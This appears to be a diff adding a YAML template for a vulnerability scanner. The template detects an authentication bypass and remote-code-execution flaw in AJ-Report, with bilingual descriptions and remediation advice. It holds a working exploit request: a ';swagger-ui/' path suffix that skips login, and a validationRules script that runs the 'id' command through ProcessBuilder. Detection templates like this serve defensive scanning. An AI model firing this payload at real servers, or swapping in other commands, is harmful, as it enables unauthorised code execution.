@@ -1,0 +1,60 @@
+Checked: false
+Id: 0
+VulnIde: vuln-01a20305-3dc4-7b6c-b12b-25d91d4e5935
+CVEId: CNVD-2024-15077
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: /dataSetParam/verification;swagger-ui/
+    Headers: 'Content-Type: application/json;charset=UTF-8'
+    PostData: '{"ParamName":"","paramDesc":"","paramType":"","sampleItem":"1","mandatory":true,"requiredFlag":1,"validationRules":"function verification(data){a = new java.lang.ProcessBuilder(\"id\").start().getInputStream();r=new java.io.BufferedReader(new java.io.InputStreamReader(a));ss='''';while((line = r.readLine()) != null){ss+=line};return ss;}"}'
+    AdditionalParams: ""
+    Remark: ;swagger-ui/ 绕过鉴权后 SSTI 执行 id
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: regex
+    ResponseIndex: 0
+    Target: body
+    Condition: match
+    Content: uid=\d+\([^)]*\)\s+gid=\d+\([^)]*\)
+    Logic: and
+    SpecialRules: []
+TestDepth: single-domain
+Verification: ""
+Confidence: 85
+Author: ""
+CweId: "CWE-78"
+CvssScore: "9.8"
+Fingerprint: ""
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: AJ-Report 鉴权绕过与远程代码执行 (CNVD-2024-15077)
+    Description: AJ-Report（大屏设计平台）1.4.0 及之前版本存在未授权访问绕过：请求路径加 ;swagger-ui/ 后缀可绕过登录鉴权；/dataSetParam/verification 接口的 validationRules 参数被当作 FreeMarker 模板执行，未认证攻击者可通过 java.lang.ProcessBuilder 执行任意命令。判定依据（只读探测一步）：POST /dataSetParam/verification;swagger-ui/，validationRules 内嵌 ProcessBuilder("id")，命中判据是响应 data 字段回显 id 命令输出（uid=..(..) gid=..(..) 格式）。uid/gid 回显签名只会来自命令执行结果，正常接口不会回显，误报率极低；修复版本移除了 ; 后缀绕过与模板执行，不会命中。本模版只执行 id（只读命令），不修改数据、不写文件。
+    Solution: 升级 AJ-Report 到 1.4.1 或更高版本（官方已修复鉴权绕过与 SSTI）。处置步骤：确认命中后按失陷排查 —— 检索访问日志中含 ;swagger-ui/ 后缀与 validationRules 的请求；核查服务器是否执行过其他命令、是否落盘 webshell；轮换服务器凭据。临时缓解：WAF/反向代理拦截路径含 ;swagger-ui/ 的请求；限制 9095 端口仅内网可达；对 /dataSetParam、/dataSource、/reportDashboard 等接口增加统一鉴权。
+    AffectedProducts: AJ-Report <= 1.4.0（1.4.1 修复）
+      【判定依据】响应体匹配正则「uid=\d+\([^)]*\)\s+gid=\d+\([^)]*\)
+  en:
+    Name: AJ-Report Authentication Bypass and Remote Code Execution (CNVD-2024-15077)
+    Description: 'AJ-Report (big-screen BI platform) versions 1.4.0 and earlier allow an unauthenticated access bypass by appending ;swagger-ui/ to the request path; the validationRules parameter of /dataSetParam/verification is evaluated as a FreeMarker template, letting unauthenticated attackers execute arbitrary commands via java.lang.ProcessBuilder. Judgment basis (read-only probe, one step): POST /dataSetParam/verification;swagger-ui/ with ProcessBuilder("id") embedded in validationRules; a hit requires the response data field to echo id command output (uid=..(..) gid=..(..) format). The uid/gid echo signature can only come from command output; normal APIs never echo it, so the false-positive rate is very low; fixed versions remove the ; suffix bypass and template evaluation and do not match. This template only executes id (a read-only command); it modifies no data and writes no files.'
+    Solution: 'Upgrade AJ-Report to 1.4.1 or later (official fix for the bypass and SSTI). Response steps: search access logs for requests with ;swagger-ui/ suffix and validationRules; check whether other commands were executed or webshells dropped; rotate server credentials. Interim mitigation: block requests whose path contains ;swagger-ui/ at the WAF/reverse proxy; restrict port 9095 to internal networks; add unified authentication to /dataSetParam, /dataSource, /reportDashboard and similar endpoints.'
+    AffectedProducts: AJ-Report <= 1.4.0 (fixed in 1.4.1)
+      【判定依据】响应体匹配正则「uid=\d+\([^)]*\)\s+gid=\d+\([^)]*\)
+PocType: yaml
+AddTime: 2026-11-22T19:30:04.8687487+08:00
+References: "https://www.cnvd.org.cn/flaw/show/CNVD-2024-15077"
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: c8d755174dddef096612e2046f3f3f3e
+Vip: 0
